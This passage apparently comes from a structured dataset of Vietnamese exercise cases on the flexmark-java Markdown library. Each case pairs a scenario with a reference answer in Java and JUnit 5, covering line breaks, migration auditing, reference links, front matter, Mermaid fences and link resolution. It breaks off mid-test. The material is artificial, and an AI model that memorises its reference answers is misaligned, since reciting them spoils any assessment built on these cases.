+          // src/main/java/com/example/docs/LineBreakNormalizerService.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.HardLineBreak;
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import com.vladsch.flexmark.util.sequence.BasedSequence;
+
+          public class LineBreakNormalizerService {
+
+              private final Parser parser = Parser.builder().build();
+              private final HtmlRenderer renderer = HtmlRenderer.builder().build();
+              private final Formatter formatter = Formatter.builder(new MutableDataSet()).build();
+
+              // Chuyen doi HardLineBreak dang "  \n" sang "\\\n" tren AST de khong bi editor xoa nham trailing spaces
+              public String convertTwoSpaceBreaksToBackslash(String markdown) {
+                  Node document = parser.parse(markdown);
+                  new NodeVisitor(new VisitHandler<>(HardLineBreak.class, br -> {
+                      if (br.getChars().toString().startsWith(" ")) {
+                          br.setChars(BasedSequence.of("\\\n"));
+                      }
+                  })).visit(document);
+                  return formatter.render(document);
+              }
+
+              public String toHtml(String markdown) {
+                  return renderer.render(parser.parse(markdown));
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/LineBreakNormalizerServiceTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class LineBreakNormalizerServiceTest {
+
+              @Test
+              void shouldDistinguishSoftAndHardLineBreakAndProtectFromTrailingTrim() {
+                  var svc = new LineBreakNormalizerService();
+                  String addressMd = "Tầng 5, Tòa nhà A  \nSố 12 Phố Huế\nHà Nội\n";
+
+                  // Dong 1->2 co 2 space -> HardLineBreak (<br />), dong 2->3 la SoftLineBreak (khong <br />)
+                  String htmlBefore = svc.toHtml(addressMd);
+                  assertTrue(htmlBefore.contains("Tầng 5, Tòa nhà A<br />\nSố 12 Phố Huế\nHà Nội"));
+
+                  // Chuyen sang '\' cuoi dong de linter xoa space khong lam mat <br />
+                  String hardenedMd = svc.convertTwoSpaceBreaksToBackslash(addressMd);
+                  String afterAggressiveTrim = hardenedMd.replaceAll("[ \\t]+(?=\\r?\\n)", "");
+                  String htmlAfter = svc.toHtml(afterAggressiveTrim);
+                  assertTrue(htmlAfter.contains("Tầng 5, Tòa nhà A<br />"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=LineBreakNormalizerServiceTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử cấu hình `.editorconfig` cho file `*.md` đặt `trim_trailing_whitespace = false` khi dùng chuẩn 2 khoảng trắng cuối dòng, hoặc quy chuẩn dùng `\` cho hard break.
+            2. Nếu tài liệu nội bộ muốn mọi xuống dòng đơn hiển thị như `<br />` (giống ghi chú GitHub comments), thử bật `HtmlRenderer.SOFT_BREAK` = `"<br />\n"` và đối chiếu kết quả trên đoạn văn dài có wrap ở cột 80 ký tự.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một dự án chuyển hàng nghìn README cũ sang flexmark Formatter để thống nhất kiểu bullet, nhưng các file có blockquote lồng danh sách và code fence với độ dài khác nhau; một số tài liệu sau khi định dạng lại không render giống trước. Đội QA cần xác định những cấu trúc AST và kết quả HTML cần được đối chiếu trong migration."
+        resolve: "Thiết lập kiểm thử đối chiếu tự động trên tập mẫu README trước khi chạy migration hàng loạt: chạy `Parser` + `HtmlRenderer` trên bản gốc và bản đã qua `Formatter`, so sánh cấu trúc HTML (DOM tree sau chuẩn hóa khoảng trắng không ý nghĩa) và kiểm tra đặc biệt các cấu trúc dễ lệch như `BlockQuote` lồng `BulletList`/`OrderedList`, `FencedCodeBlock` chứa dấu fence lồng nhau (cần fence dài hơn hoặc `~~~`), bảng thiếu dòng phân cách và `SetextHeading`. Khoanh vùng các tệp sai khác để điều chỉnh tùy chọn `Formatter` hoặc xử lý thủ công có kiểm soát."
+        knowledge: "Các cấu trúc lồng nhau nhiều lớp (blockquote chứa list, list chứa code fence có fence lồng nhau) rất nhạy cảm với quy tắc lazy continuation và độ dài fence mở/đóng trong CommonMark. Đối chiếu kết quả HTML/AST trước và sau khi format (semantic equivalence testing) trên kho tài liệu thực tế giúp phát hiện sớm các góc cạnh cú pháp bị biến đổi ngữ nghĩa."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi chạy migration hàng loạt hàng nghìn README chỉ bằng `formatter.render(...)` mà không có bước kiểm tra tương đương HTML/AST, các cấu trúc lồng nhau tinh vi (như `BlockQuote` có lazy continuation line lồng `BulletList`, `FencedCodeBlock` dùng 4 backtick chứa ví dụ 3 backtick bên trong, hoặc `SetextHeading`) có thể bị đổi cấu trúc khi parse lại.
+          - **Phản ví dụ lỗi:** Một README viết ````` ````markdown\n```bash\necho 1\n```\n```` ````` hoặc blockquote `> - Mục 1\nVẫn trong mục 1`; nếu formatter thu ngắn fence thành 3 backtick hoặc làm mất dấu `>` ở dòng tiếp nối, khối code bị vỡ đôi hoặc dòng văn bản bị đẩy ra khỏi `<blockquote>`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`ReadmeMigrationAuditor` đối chiếu DOM & AST + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/ReadmeMigrationAuditor.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.tables.TablesExtension;
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import com.vladsch.flexmark.util.format.options.ListBulletMarker;
+          import org.jsoup.Jsoup;
+
+          import java.util.List;
+
+          public class ReadmeMigrationAuditor {
+
+              public record AuditResult(boolean equivalent, String formattedMarkdown, String diffSummary) {}
+
+              private final Parser parser;
+              private final Formatter formatter;
+              private final HtmlRenderer renderer;
+
+              public ReadmeMigrationAuditor() {
+                  MutableDataSet opts = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(TablesExtension.create()))
+                      .set(Formatter.LIST_BULLET_MARKER, ListBulletMarker.DASH);
+                  this.parser = Parser.builder(opts).build();
+                  this.formatter = Formatter.builder(opts).build();
+                  this.renderer = HtmlRenderer.builder(opts).build();
+              }
+
+              public AuditResult formatAndAudit(String originalMd) {
+                  Node origDoc = parser.parse(originalMd);
+                  String origDom = canonicalHtml(renderer.render(origDoc));
+
+                  String formatted = formatter.render(origDoc);
+                  String afterDom = canonicalHtml(renderer.render(parser.parse(formatted)));
+
+                  boolean eq = origDom.equals(afterDom);
+                  String summary = eq ? "EQUIVALENT" : "DRIFT:\n--- BEFORE ---\n" + origDom + "\n--- AFTER ---\n" + afterDom;
+                  return new AuditResult(eq, formatted, summary);
+              }
+
+              private String canonicalHtml(String rawHtml) {
+                  var doc = Jsoup.parseBodyFragment(rawHtml);
+                  doc.outputSettings().prettyPrint(false);
+                  return doc.body().html().replaceAll("\\s+", " ").trim();
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/ReadmeMigrationAuditorTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class ReadmeMigrationAuditorTest {
+
+              @Test
+              void shouldVerifyNestedBlockquoteListAndLongCodeFenceEquivalence() {
+                  String complexReadme = "> * Mục trong blockquote\n"
+                                       + "> * Mục hai\n\n"
+                                       + "````markdown\n"
+                                       + "```bash\n"
+                                       + "echo inside\n"
+                                       + "```\n"
+                                       + "````\n";
+
+                  var result = new ReadmeMigrationAuditor().formatAndAudit(complexReadme);
+                  assertTrue(result.equivalent(), result.diffSummary());
+                  assertTrue(result.formattedMarkdown().contains("- Mục trong blockquote"));
+                  assertTrue(result.formattedMarkdown().contains("````markdown"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử migration QA:**
+            ```bash
+            mvn test -Dtest=ReadmeMigrationAuditorTest
+            ```
+          - **Case biên thực hành:**
+            1. Bổ sung thêm bước đếm số node theo loại (`BlockQuote`, `BulletList`, `FencedCodeBlock`, `TableBlock`, `Link`, `Heading`) giữa `origDoc` và `parser.parse(formatted)` để định vị ngay loại node nào bị lệch khi chạy audit trên 1.000 file README thật.
+            2. Với các file báo `DRIFT`, đưa vào danh sách ngoại lệ review thủ công trước khi commit hàng loạt.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: "Ngữ cảnh Parser, siêu dữ liệu, code fence chuyên biệt và phân giải liên kết"
+    cases:
+      - index: 0
+        situation: "Một file Markdown chứa các link reference được khai báo cuối tài liệu; nhóm tách nội dung thành nhiều đoạn rồi parse từng đoạn độc lập để tăng tốc, làm các liên kết tham chiếu ở phần đầu mất đích. Người học cần đánh giá phạm vi ngữ cảnh của Parser và những thành phần cần được giữ khi xử lý tài liệu theo từng phần."
+        resolve: "Không tách rời từng phần tài liệu để parse độc lập khi tài liệu có sử dụng `Reference` (`[text][id]`), footnote (`FootnoteExtension`) hoặc quy tắc numbering/ID toàn cục. Parse toàn bộ tài liệu trong một lần để `Parser` xây dựng đầy đủ `ReferenceRepository` ở pha phân tích block trước khi phân giải inline; nếu bắt buộc xử lý song song cho hệ thống rất lớn, chỉ chia song song ở cấp từng tệp độc lập hoặc truyền kèm ngữ cảnh định nghĩa reference toàn tệp."
+        knowledge: "Cú pháp CommonMark cho phép khai báo link reference ở bất kỳ đâu trong tài liệu (thường ở cuối file) để các node `LinkRef` ở phía trước tham chiếu tới. Quy trình parse của flexmark gồm pha phân tích cấu trúc khối (thu thập mọi `Reference` vào `ReferenceRepository` của `Document`) trước pha phân giải inline; cắt nhỏ file để parse riêng rẽ sẽ làm mất bảng tra cứu toàn cục này."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Tài liệu đặt `[tài liệu API][api-docs]` ở dòng 5 nhưng khai báo `[api-docs]: https://docs.internal/api` ở dòng 400 (cuối file). Khi chia cắt tài liệu theo từng chương rồi gọi `parser.parse(chunk)` riêng lẻ, chương 1 không chứa `Reference` ở cuối file trong `ReferenceRepository` của nó.
+          - **Phản ví dụ lỗi:** Sau khi nối HTML của các phần đã parse riêng lẻ, `[tài liệu API][api-docs]` bị render thành văn bản thuần `[tài liệu API][api-docs]` (không tạo thẻ `<a href="...">`), làm hỏng toàn bộ liên kết tham chiếu ở nửa đầu tài liệu.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Whole-Document Context vs Broken Chunk Parse Demo Test)
+
+          ```java
+          // src/main/java/com/example/docs/ReferenceAwareRenderer.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+
+          import java.util.List;
+          import java.util.concurrent.CompletableFuture;
+
+          public class ReferenceAwareRenderer {
+
+              private final Parser parser = Parser.builder().build();
+              private final HtmlRenderer renderer = HtmlRenderer.builder().build();
+
+              // BEFORE (Loi): Cat 1 tai lieu thanh nhieu chunk de parse doc lap -> mat ReferenceRepository!
+              public String renderBrokenBySplittingChunks(List<String> chunksOfSameDoc) {
+                  StringBuilder sb = new StringBuilder();
+                  for (String chunk : chunksOfSameDoc) {
+                      sb.append(renderer.render(parser.parse(chunk)));
+                  }
+                  return sb.toString();
+              }
+
+              // AFTER 1: Parse tron ven tung tai lieu de thu thap du ReferenceRepository pha block
+              public String renderFullDocument(String fullMarkdown) {
+                  Document doc = parser.parse(fullMarkdown);
+                  return renderer.render(doc);
+              }
+
+              // AFTER 2: Neu can song song hoa, chi chia song song theo TUNG FILE doc lap
+              public List<String> renderMultipleFilesInParallel(List<String> independentFiles) {
+                  List<CompletableFuture<String>> tasks = independentFiles.stream()
+                      .map(md -> CompletableFuture.supplyAsync(() -> renderFullDocument(md)))
+                      .toList();
+                  return tasks.stream().map(CompletableFuture::join).toList();
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/ReferenceAwareRendererTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class ReferenceAwareRendererTest {
+
+              @Test
+              void shouldParseWholeDocumentSoEndOfFileReferencesResolveCorrectly() {
+                  String part1 = "Xem chi tiết tại [Tài liệu API][api-doc].\n\n";
+                  String part2 = "[api-doc]: https://docs.internal/api\n";
+                  var svc = new ReferenceAwareRenderer();
+
+                  // Before: cat chunk lam mat link <a href=...>
+                  String broken = svc.renderBrokenBySplittingChunks(List.of(part1, part2));
+                  assertFalse(broken.contains("<a href=\"https://docs.internal/api\""));
+
+                  // After: parse tron ven ca tai lieu -> link tham chieu cuoi file phan giai chinh xac
+                  String valid = svc.renderFullDocument(part1 + part2);
+                  assertTrue(valid.contains("<a href=\"https://docs.internal/api\">Tài liệu API</a>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=ReferenceAwareRendererTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử với `FootnoteExtension` (`[^1]` ở đầu bài và `[^1]: giải thích` ở cuối bài) hoặc `TocExtension`: tất cả đều là phụ thuộc ngữ cảnh toàn tài liệu nên bắt buộc phải parse nguyên tài liệu.
+            2. Lưu ý `Parser` và `HtmlRenderer` của flexmark là thread-safe sau khi `.build()`, nên có thể chia sẻ singleton để chạy song song theo từng file độc lập.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một trang hướng dẫn lưu cấu hình bài viết trong front matter ở đầu file rồi bên dưới là CommonMark; parser hiện coi toàn bộ phần metadata như một đoạn văn hoặc đường phân cách, khiến trường title xuất hiện trong nội dung HTML. Nhóm cần xác định cấu hình extension và ranh giới giữa siêu dữ liệu với nội dung chính."
+        resolve: "Thêm module `flexmark-ext-yaml-front-matter` và bật `YamlFrontMatterExtension.create()` trong danh sách extension của cả `Parser` và `HtmlRenderer`/`Formatter`. Sau khi parse, dùng `AbstractYamlFrontMatterVisitor` để trích xuất các cặp khóa-giá trị siêu dữ liệu (`title`, `author`, `tags`, ...) từ `YamlFrontMatterBlock` đưa vào mô hình trang, còn `HtmlRenderer` mặc định sẽ không in phần front matter ra HTML nội dung chính."
+        knowledge: "Front matter YAML (`--- ... ---` ở đầu tài liệu) không nằm trong chuẩn CommonMark, nên parser thuần sẽ diễn giải `---` thành `ThematicBreak` (`<hr />`) hoặc `SetextHeading` và phần nội dung thành `Paragraph`. `YamlFrontMatterExtension` tách rạch ròi khối siêu dữ liệu đầu tệp thành `YamlFrontMatterBlock` để trích xuất có cấu trúc mà không làm rò rỉ metadata vào HTML hiển thị."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Parser mặc định chỉ hiểu CommonMark, không có `YamlFrontMatterExtension`. Khi gặp khối:
+            ```markdown
+            ---
+            title: Hướng dẫn triển khai
+            tags: [java, spring]
+            ---
+            ```
+            Parser hiểu dòng `---` đầu là `<hr />`, còn `title: Hướng dẫn triển khai` cùng dòng `---` cuối biến thành `SetextHeading` (`<h2>title: ...</h2>`).
+          - **Phản ví dụ lỗi:** Trường cấu hình nội bộ (`title`, `draft: true`, `internalOwner`) bị in thẳng lên trang HTML hiển thị cho khách hàng.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`YamlFrontMatterExtension` + `AbstractYamlFrontMatterVisitor` + Test)
+
+          ```xml
+          <!-- pom.xml dependency -->
+          <dependency>
+            <groupId>com.vladsch.flexmark</groupId>
+            <artifactId>flexmark-ext-yaml-front-matter</artifactId>
+            <version>0.64.8</version>
+          </dependency>
+          ```
+
+          ```java
+          // src/main/java/com/example/docs/FrontMatterPageRenderer.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.yaml.front.matter.AbstractYamlFrontMatterVisitor;
+          import com.vladsch.flexmark.ext.yaml.front.matter.YamlFrontMatterExtension;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+
+          import java.util.List;
+          import java.util.Map;
+
+          public class FrontMatterPageRenderer {
+
+              public record RenderedPage(Map<String, List<String>> metadata, String bodyHtml) {}
+
+              private final Parser parser;
+              private final HtmlRenderer renderer;
+
+              public FrontMatterPageRenderer() {
+                  MutableDataSet options = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(YamlFrontMatterExtension.create()));
+                  this.parser = Parser.builder(options).build();
+                  this.renderer = HtmlRenderer.builder(options).build();
+              }
+
+              public RenderedPage parseAndRender(String markdownWithFrontMatter) {
+                  Node document = parser.parse(markdownWithFrontMatter);
+
+                  // Trich xuat co cau truc metadata tu YamlFrontMatterBlock
+                  AbstractYamlFrontMatterVisitor fmVisitor = new AbstractYamlFrontMatterVisitor();
+                  fmVisitor.visit(document);
+
+                  // HtmlRenderer voi YamlFrontMatterExtension se tu dong an front matter khoi bodyHtml
+                  String bodyHtml = renderer.render(document);
+                  return new RenderedPage(fmVisitor.getData(), bodyHtml);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/FrontMatterPageRendererTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class FrontMatterPageRendererTest {
+
+              @Test
+              void shouldExtractFrontMatterMetadataWithoutLeakingIntoHtmlBody() {
+                  String md = "---\n"
+                            + "title: Hướng dẫn Flexmark\n"
+                            + "tags:\n"
+                            + "  - java\n"
+                            + "  - markdown\n"
+                            + "---\n\n"
+                            + "# Nội dung chính\n\nĐoạn văn mở đầu.\n";
+
+                  var page = new FrontMatterPageRenderer().parseAndRender(md);
+                  assertEquals(List.of("Hướng dẫn Flexmark"), page.metadata().get("title"));
+                  assertEquals(List.of("java", "markdown"), page.metadata().get("tags"));
+                  assertFalse(page.bodyHtml().contains("title:"));
+                  assertTrue(page.bodyHtml().contains("<h1>Nội dung chính</h1>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=FrontMatterPageRendererTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm ký tự BOM (`\uFEFF`) hoặc dòng trống trước `---` đầu file: `YamlFrontMatterExtension` yêu cầu `---` nằm ở ngay đầu tài liệu (dòng 1) -> luôn cắt BOM UTF-8 trước khi đưa vào parser.
+            2. Kiểm tra văn bản có `---` nằm ở giữa bài (horizontal rule): xác nhận `---` ở giữa bài vẫn render thành `<hr />` chứ không bị hiểu nhầm là front matter.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một hệ thống tài liệu kỹ thuật có code fence ghi ngôn ngữ mermaid để renderer khác xử lý thành sơ đồ; bước xuất HTML từ flexmark lại biến nó thành code block thông thường và chức năng xem sơ đồ biến mất. Đội phát triển cần phân tích thông tin ngôn ngữ ở fenced code block và thỏa thuận giữa parser Markdown với bộ hiển thị chuyên biệt."
+        resolve: "Kiểm tra chuỗi info string của `FencedCodeBlock` (`node.getInfo()`) và quy ước thẻ/lớp CSS mà thư viện Mermaid phía client hoặc bộ render server kỳ vọng (ví dụ `<div class=\"mermaid\">...</div>` hay `<pre><code class=\"language-mermaid\">...</code></pre>`). Cài đặt một `NodeRenderer` tùy biến (hoặc `AttributeProvider`) chỉ áp dụng riêng cho `FencedCodeBlock` có `info` là `mermaid` để xuất đúng thẻ và thuộc tính thỏa thuận với bộ vẽ sơ đồ, trong khi các ngôn ngữ lập trình khác vẫn dùng `HtmlRenderer` mặc định."
+        knowledge: "Mặc định `HtmlRenderer` của flexmark xuất `FencedCodeBlock` có info string `mermaid` thành `<pre><code class=\"language-mermaid\">...</code></pre>` (đã escape ký tự HTML). Để bộ hiển thị chuyên biệt nhận diện và dựng sơ đồ chính xác, cần thống nhất giao ước đầu ra HTML (class CSS, thẻ bao, quy tắc escape) và tùy biến `NodeRenderer` có chọn lọc cho đúng info string mục tiêu."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Thư viện Mermaid.js phía trình duyệt mặc định tìm các thẻ `<div class="mermaid">...</div>` (hoặc `<pre class="mermaid">...`), còn `HtmlRenderer` mặc định của flexmark xuất `FencedCodeBlock` với info string `mermaid` thành `<pre><code class="language-mermaid">...</code></pre>`.
+          - **Phản ví dụ lỗi:** Khi đổi sang dùng flexmark, mọi sơ đồ `sequenceDiagram` / `flowchart` trong tài liệu kiến trúc đều hiển thị thành đoạn code text thô thay vì sơ đồ trực quan.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`MermaidFenceNodeRenderer` tùy chọn + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/MermaidFenceNodeRenderer.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.FencedCodeBlock;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.html.HtmlWriter;
+          import com.vladsch.flexmark.html.renderer.NodeRenderer;
+          import com.vladsch.flexmark.html.renderer.NodeRendererContext;
+          import com.vladsch.flexmark.html.renderer.NodeRendererFactory;
+          import com.vladsch.flexmark.html.renderer.NodeRenderingHandler;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import org.jetbrains.annotations.NotNull;
+
+          import java.util.Set;
+
+          public class MermaidFenceNodeRenderer implements NodeRenderer {
+
+              @Override
+              public Set<NodeRenderingHandler<?>> getNodeRenderingHandlers() {
+                  return Set.of(new NodeRenderingHandler<>(FencedCodeBlock.class, this::render));
+              }
+
+              private void render(FencedCodeBlock node, NodeRendererContext context, HtmlWriter html) {
+                  String info = node.getInfo().toString().trim();
+                  if ("mermaid".equalsIgnoreCase(info)) {
+                      // Xuat dung hop dong ma Mermaid.js phia client mong doi, van escape HTML an toan!
+                      html.line();
+                      html.attr("class", "mermaid").withAttr().tag("pre");
+                      html.text(node.getContentChars().normalizeEOL());
+                      html.tag("/pre");
+                      html.line();
+                      return;
+                  }
+                  // Cac ngon ngu khac (java, bash, json...) uy quyen lai cho NodeRenderer mac dinh
+                  context.delegateRender();
+              }
+
+              public static class Factory implements NodeRendererFactory {
+                  @Override
+                  public @NotNull NodeRenderer apply(@NotNull DataHolder options) {
+                      return new MermaidFenceNodeRenderer();
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MermaidFenceNodeRendererTest.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MermaidFenceNodeRendererTest {
+
+              @Test
+              void shouldRenderMermaidFenceAsPreClassMermaidAndKeepJavaAsDefaultCodeBlock() {
+                  Parser parser = Parser.builder().build();
+                  HtmlRenderer renderer = HtmlRenderer.builder()
+                      .nodeRendererFactory(new MermaidFenceNodeRenderer.Factory())
+                      .build();
+
+                  String md = "```mermaid\n"
+                            + "flowchart LR\n"
+                            + "  A-->B\n"
+                            + "```\n\n"
+                            + "```java\n"
+                            + "int x = 1;\n"
+                            + "```\n";
+
+                  String html = renderer.render(parser.parse(md));
+                  assertTrue(html.contains("<pre class=\"mermaid\">flowchart LR\n  A--&gt;B\n</pre>"));
+                  assertTrue(html.contains("<pre><code class=\"language-java\">int x = 1;\n</code></pre>"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=MermaidFenceNodeRendererTest
+            ```
+          - **Case biên thực hành:**
+            1. Chú ý dùng `html.text(...)` (không dùng `html.raw(...)`!) bên trong `MermaidFenceNodeRenderer` để `A-->B` hay chuỗi `<script>` nếu bị lồng trong khối mermaid vẫn được escape an toàn khỏi XSS, trong khi Mermaid.js đọc `textContent` của `<pre class="mermaid">` vẫn nhận đúng `A-->B`.
+            2. Thử dùng thông tin mở rộng sau ngôn ngữ như ```` ```mermaid title="Flow" ````: tách token đầu tiên (`info.split("\\s+")[0]`) khi kiểm tra `"mermaid"`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một wiki Java sử dụng Markdown chứa đường dẫn ảnh tương đối; khi lấy cùng nội dung hiển thị trên trang con và trên trang tổng hợp, ảnh ở trang tổng hợp trỏ sai thư mục mặc dù nội dung parse đúng. Người học cần xác định ranh giới giữa AST, URL nguồn và cách resolve liên kết theo ngữ cảnh trang."
+        resolve: "Giữ nguyên đường dẫn tương đối trong nội dung Markdown và cây AST gốc (không ghi đè cố định vào nguồn lưu trữ), đồng thời triển khai một `LinkResolver` (qua `LinkResolverFactory` trong `HtmlRenderer`) nhận ngữ cảnh URL gốc của bài viết nguồn để phân giải đường dẫn ảnh/liên kết tương đối sang đường dẫn chuẩn (canonical/absolute path) tại thời điểm render HTML cho từng trang hiển thị (trang con hay trang tổng hợp)."
+        knowledge: "AST phản ánh cấu trúc và đường dẫn tương đối như tác giả viết trong tài liệu nguồn, còn việc đường dẫn tương đối trỏ tới đâu phụ thuộc vào URL cơ sở (base URI) của trang đang hiển thị trong trình duyệt. `LinkResolver` của flexmark-java là điểm mở rộng chuẩn để biến đổi `ResolvedLink` theo ngữ cảnh kết xuất mà không làm biến dạng tài liệu gốc."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Bài viết lưu tại `/docs/guides/setup.md` chứa ảnh tương đối `![Sơ đồ](./images/flow.png)`. Khi xem trên trang con `/docs/guides/setup`, trình duyệt phân giải `./images/flow.png` thành `/docs/guides/images/flow.png` (đúng). Nhưng khi nhúng bài viết vào trang tổng hợp `/docs/overview`, trình duyệt phân giải thành `/docs/images/flow.png` (lỗi `404 Not Found`) vì URL gốc của tài liệu nguồn đã mất.
+          - **Phản ví dụ lỗi:** Nếu sửa cứng đường dẫn trong file Markdown gốc theo URL trang tổng hợp thì khi mở trang con hoặc di chuyển thư mục wiki, ảnh lại hỏng tiếp.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`ContextBaseUriLinkResolver` + `DataKey` Context + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/ContextAwareWikiLinkResolver.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.Image;
+          import com.vladsch.flexmark.ast.Link;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.html.LinkResolver;
+          import com.vladsch.flexmark.html.LinkResolverFactory;
+          import com.vladsch.flexmark.html.renderer.LinkResolverBasicContext;
+          import com.vladsch.flexmark.html.renderer.LinkStatus;
+          import com.vladsch.flexmark.html.renderer.ResolvedLink;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.DataKey;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.jetbrains.annotations.NotNull;
+          import org.jetbrains.annotations.Nullable;
+
+          import java.net.URI;
+          import java.util.Set;
+
+          public class ContextAwareWikiLinkResolver implements LinkResolver {
+
+              public static final DataKey<URI> SOURCE_DOC_BASE_URI =
+                  new DataKey<>("SOURCE_DOC_BASE_URI", URI.create("/"));
+
+              @Override
+              public @NotNull ResolvedLink resolveLink(@NotNull Node node,
+                                                       @NotNull LinkResolverBasicContext context,
+                                                       @NotNull ResolvedLink link) {
+                  if (!(node instanceof Image || node instanceof Link)) {
+                      return link;
+                  }
+                  String rawUrl = link.getUrl();
+                  if (rawUrl.startsWith("http://") || rawUrl.startsWith("https://") || rawUrl.startsWith("#")) {
+                      return link;
+                  }
+                  URI baseUri = SOURCE_DOC_BASE_URI.get(context.getOptions());
+                  String resolved = baseUri.resolve(rawUrl).toString();
+                  return link.withStatus(LinkStatus.VALID).withUrl(resolved);
+              }
+
+              public static String renderForPage(String markdown, URI sourceBaseUri) {
+                  MutableDataSet opts = new MutableDataSet().set(SOURCE_DOC_BASE_URI, sourceBaseUri);
+                  Parser parser = Parser.builder(opts).build();
+                  HtmlRenderer renderer = HtmlRenderer.builder(opts)
+                      .linkResolverFactory(new Factory())
+                      .build();
+                  return renderer.render(parser.parse(markdown));
+              }
+
+              public static class Factory implements LinkResolverFactory {
+                  @Override public @Nullable Set<Class<?>> getAfterDependents() { return null; }
+                  @Override public @Nullable Set<Class<?>> getBeforeDependents() { return null; }
+                  @Override public boolean affectsGlobalScope() { return false; }
+                  @Override public @NotNull LinkResolver apply(@NotNull LinkResolverBasicContext context) {
+                      return new ContextAwareWikiLinkResolver();
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/ContextAwareWikiLinkResolverTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.net.URI;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class ContextAwareWikiLinkResolverTest {
+
+              @Test
+              void shouldResolveRelativeImageAgainstSourceDocumentBaseUri() {
+                  String md = "![Sơ đồ](./images/flow.png) và [Chi tiết](../ref/api.md)";
+                  URI docLocation = URI.create("/wiki/guides/setup/");
+
